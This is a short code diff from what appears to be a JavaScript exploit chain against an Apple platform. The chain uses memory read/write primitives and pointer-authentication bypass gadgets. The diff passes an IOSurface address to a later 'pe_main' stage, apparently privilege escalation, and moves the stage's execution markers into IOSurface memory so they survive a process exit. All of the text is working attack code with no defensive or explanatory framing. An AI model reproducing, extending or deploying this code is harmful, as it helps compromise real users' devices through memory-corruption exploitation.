@@ -7380,6 +7380,9 @@
     LOG(`xpac_gadget:${xpac_gadget.hex()}`);
     mpd_write64(new_func_offsets_buffer + idx * 0x8n, xpac_gadget);
     idx += 0x1n;
+    // Entry 14: IOSurface remote address for marker communication (pe_main writes here)
+    mpd_write64(new_func_offsets_buffer + idx * 0x8n, surface_address_remote);
+    idx += 0x1n;
     // VERIFY func_offsets buffer writes by reading back each entry
     LOG("[MPD] Verifying func_offsets_buffer writes...");
     let verify_idx = 0n;
@@ -7398,7 +7401,8 @@
       fcall_14_args_write_x8,
       jsvm_isNAN_fcall_gadget,
       jsvm_isNAN_fcall_gadget2,
-      xpac_gadget
+      xpac_gadget,
+      surface_address_remote
     ];
     for (let i = 0n; i < BigInt(verify_expected.length); i++) {
       let read_val = mpd_read64(new_func_offsets_buffer + i * 0x8n);
@@ -7489,10 +7493,13 @@
     } catch (e) {
       LOG("[MPD] mpd_evaluateScript threw: " + e);
     }
-    // Read back pe_main.js execution markers
-    let pe_marker0 = mpd_read64(new_func_offsets_buffer + 0x3F00n);
+    // Read back pe_main.js execution markers from IOSurface (survives MPD exit)
+    let pe_marker0 = uread64(surface_address + 0x3F00n);
     LOG(`[MPD] pe_main markers: [0x3F00]=${pe_marker0.hex()}`);
     switch(pe_marker0) {
+      case 0x5050505050505050n:
+        LOG("[MPD] pe_main: pe() entered [PPPP]");
+        break;
       case 0x4141414141414141n:
         LOG("[MPD] pe_main: pe() returned OK [AAAA]");
         break;
